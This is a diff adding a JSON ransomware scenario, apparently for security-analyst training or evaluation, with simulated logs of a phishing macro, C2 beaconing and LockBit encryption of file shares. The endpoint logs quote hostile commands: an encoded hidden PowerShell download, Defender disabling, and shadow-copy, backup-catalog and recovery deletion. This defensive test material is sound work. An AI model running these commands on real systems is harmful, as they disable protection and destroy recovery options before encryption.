@@ -1,0 +1,63 @@
+{
+  "meta": {
+    "id": "07_ransomware",
+    "name": "Ransomware Deployment via Living-off-the-Land",
+    "description": "A phishing-delivered loader establishes C2, disables Defender and shadow copies, then deploys ransomware that mass-encrypts files across the file servers. Affiliate-style LockBit playbook.",
+    "mitre_techniques": ["T1486", "T1490", "T1562.001", "T1059.001", "T1021.002"],
+    "severity": "critical"
+  },
+  "alert": {
+    "id": "alert-007",
+    "type": "Mass File Encryption Activity Detected",
+    "severity": "critical",
+    "source_ip": "10.10.4.23",
+    "target_user": "p.alvarez",
+    "target_host": "CORP-FILE01",
+    "timestamp": "2025-04-12T03:47:55Z",
+    "scenario_id": "07_ransomware"
+  },
+  "auth_logs": [
+    {"timestamp": "2025-04-11T16:42:11Z", "source_ip": "10.10.4.23", "username": "p.alvarez", "target_host": "CORP-WS-023", "event_type": "success", "failure_reason": null, "logon_type": "Interactive"},
+    {"timestamp": "2025-04-12T02:14:08Z", "source_ip": "10.10.4.23", "username": "p.alvarez", "target_host": "CORP-FILE01", "event_type": "success", "failure_reason": null, "logon_type": "Network", "note": "Network logon at 2:14am — well outside business hours"},
+    {"timestamp": "2025-04-12T02:16:22Z", "source_ip": "10.10.4.23", "username": "p.alvarez", "target_host": "CORP-FILE02", "event_type": "success", "failure_reason": null, "logon_type": "Network"},
+    {"timestamp": "2025-04-12T02:18:09Z", "source_ip": "10.10.4.23", "username": "p.alvarez", "target_host": "CORP-FILE03", "event_type": "success", "failure_reason": null, "logon_type": "Network"},
+    {"timestamp": "2025-04-12T03:42:18Z", "source_ip": "10.10.4.23", "username": "p.alvarez", "target_host": "CORP-FILE01", "event_type": "success", "failure_reason": null, "logon_type": "Network", "note": "Re-authentication right before encryption activity starts"}
+  ],
+  "network_logs": [
+    {"timestamp": "2025-04-11T16:43:02Z", "source_ip": "10.10.4.23", "dest_ip": "198.51.100.42", "dest_port": 443, "protocol": "TCP", "bytes_sent": 8200, "bytes_received": 514200, "connection_count": 1, "duration_seconds": 11, "note": "Initial stage-2 payload download"},
+    {"timestamp": "2025-04-11T16:45:00Z", "source_ip": "10.10.4.23", "dest_ip": "198.51.100.42", "dest_port": 443, "protocol": "TCP", "bytes_sent": 1100, "bytes_received": 920, "connection_count": 144, "duration_seconds": 43200, "note": "Beaconing pattern — every ~5 min for 12 hours"},
+    {"timestamp": "2025-04-12T02:14:00Z", "source_ip": "10.10.4.23", "dest_ip": "10.10.3.10", "dest_port": 445, "protocol": "TCP", "bytes_sent": 124200, "bytes_received": 56000, "connection_count": 1, "duration_seconds": 18, "note": "SMB to CORP-FILE01"},
+    {"timestamp": "2025-04-12T02:16:00Z", "source_ip": "10.10.4.23", "dest_ip": "10.10.3.11", "dest_port": 445, "protocol": "TCP", "bytes_sent": 124200, "bytes_received": 56000, "connection_count": 1, "duration_seconds": 18},
+    {"timestamp": "2025-04-12T02:18:00Z", "source_ip": "10.10.4.23", "dest_ip": "10.10.3.12", "dest_port": 445, "protocol": "TCP", "bytes_sent": 124200, "bytes_received": 56000, "connection_count": 1, "duration_seconds": 18},
+    {"timestamp": "2025-04-12T03:47:45Z", "source_ip": "10.10.4.23", "dest_ip": "198.51.100.42", "dest_port": 443, "protocol": "TCP", "bytes_sent": 42000, "bytes_received": 1840, "connection_count": 1, "duration_seconds": 7, "note": "Final beacon — 'encryption complete' signal"}
+  ],
+  "endpoint_logs": [
+    {"timestamp": "2025-04-11T16:42:45Z", "hostname": "CORP-WS-023", "username": "p.alvarez", "event_type": "process_creation", "process_name": "winword.exe", "parent_process": "outlook.exe", "command_line": "winword.exe /n \"C:\\Users\\p.alvarez\\Downloads\\Q2_Invoice_Pending.docm\"", "pid": 5102, "parent_pid": 4080, "note": "Macro-enabled doc opened from Outlook"},
+    {"timestamp": "2025-04-11T16:43:00Z", "hostname": "CORP-WS-023", "username": "p.alvarez", "event_type": "process_creation", "process_name": "powershell.exe", "parent_process": "winword.exe", "command_line": "powershell -nop -w hidden -ep bypass -enc JABjAD0ATgBlAHcALQBPAGIAagBlAGMAdAAgAE4AZQB0AC4AVwBlAGIAQwBsAGkAZQBuAHQAOwAkAGMALgBEAG8AdwBuAGwAbwBhAGQARgBpAGwAZQAo", "pid": 5118, "parent_pid": 5102, "note": "Winword spawning PowerShell — classic phishing→macro→loader chain"},
+    {"timestamp": "2025-04-11T16:43:08Z", "hostname": "CORP-WS-023", "username": "p.alvarez", "event_type": "file_write", "process_name": "powershell.exe", "file_path": "C:\\ProgramData\\update_check.exe", "pid": 5118, "parent_pid": 5102, "note": "Stage-2 binary dropped"},
+    {"timestamp": "2025-04-12T02:12:33Z", "hostname": "CORP-WS-023", "username": "p.alvarez", "event_type": "process_creation", "process_name": "powershell.exe", "parent_process": "update_check.exe", "command_line": "powershell -c \"Set-MpPreference -DisableRealtimeMonitoring $true -DisableBehaviorMonitoring $true -DisableIOAVProtection $true\"", "pid": 6201, "parent_pid": 5990, "note": "Defender being disabled"},
+    {"timestamp": "2025-04-12T02:13:01Z", "hostname": "CORP-WS-023", "username": "p.alvarez", "event_type": "process_creation", "process_name": "vssadmin.exe", "parent_process": "cmd.exe", "command_line": "vssadmin.exe delete shadows /all /quiet", "pid": 6225, "parent_pid": 6210, "note": "Shadow copies being wiped — classic ransomware pre-encryption step"},
+    {"timestamp": "2025-04-12T02:13:08Z", "hostname": "CORP-WS-023", "username": "p.alvarez", "event_type": "process_creation", "process_name": "wbadmin.exe", "parent_process": "cmd.exe", "command_line": "wbadmin.exe delete catalog -quiet", "pid": 6231, "parent_pid": 6210},
+    {"timestamp": "2025-04-12T02:13:15Z", "hostname": "CORP-WS-023", "username": "p.alvarez", "event_type": "process_creation", "process_name": "bcdedit.exe", "parent_process": "cmd.exe", "command_line": "bcdedit.exe /set {default} recoveryenabled No", "pid": 6234, "parent_pid": 6210, "note": "Windows recovery disabled — anti-rollback"},
+    {"timestamp": "2025-04-12T03:42:55Z", "hostname": "CORP-FILE01", "username": "p.alvarez", "event_type": "file_write", "process_name": "lockbit.exe", "file_path": "\\\\CORP-FILE01\\Shares\\Finance\\Q1_Reports.xlsx.lockbit", "pid": 7782, "parent_pid": 7701, "note": "First encrypted file — .lockbit extension appended"},
+    {"timestamp": "2025-04-12T03:43:00Z", "hostname": "CORP-FILE01", "username": "p.alvarez", "event_type": "file_write", "process_name": "lockbit.exe", "file_path": "\\\\CORP-FILE01\\Shares\\Finance\\Q2_Forecast.xlsx.lockbit", "pid": 7782, "parent_pid": 7701},
+    {"timestamp": "2025-04-12T03:43:00Z", "hostname": "CORP-FILE01", "username": "p.alvarez", "event_type": "file_write", "process_name": "lockbit.exe", "file_path": "\\\\CORP-FILE01\\Shares\\HR\\Employee_Records.xlsx.lockbit", "pid": 7782, "parent_pid": 7701},
+    {"timestamp": "2025-04-12T03:47:50Z", "hostname": "CORP-FILE01", "username": "p.alvarez", "event_type": "file_write", "process_name": "lockbit.exe", "file_path": "\\\\CORP-FILE01\\Shares\\!_RESTORE_FILES_!.txt", "pid": 7782, "parent_pid": 7701, "note": "Ransom note dropped — 'Pay 12 BTC to recover your files'"}
+  ],
+  "users": {
+    "p.alvarez": {
+      "username": "p.alvarez",
+      "full_name": "Patricia Alvarez",
+      "department": "Operations",
+      "role": "Operations Manager",
+      "typical_hours": "08:30-17:30 Mon-Fri",
+      "normal_locations": ["10.10.4.23"],
+      "admin_privileges": false,
+      "domain_admin": false,
+      "recent_access_changes": "Granted write access to \\\\CORP-FILE01\\Shares\\Operations on 2025-03-28 (project rollout)",
+      "mfa_enrolled": true,
+      "last_password_change": "2025-02-14T10:00:00Z",
+      "notes": "Operations manager — has broad write access to most file shares. Account showed activity at 2:14am which is highly anomalous."
+    }
+  }
+}
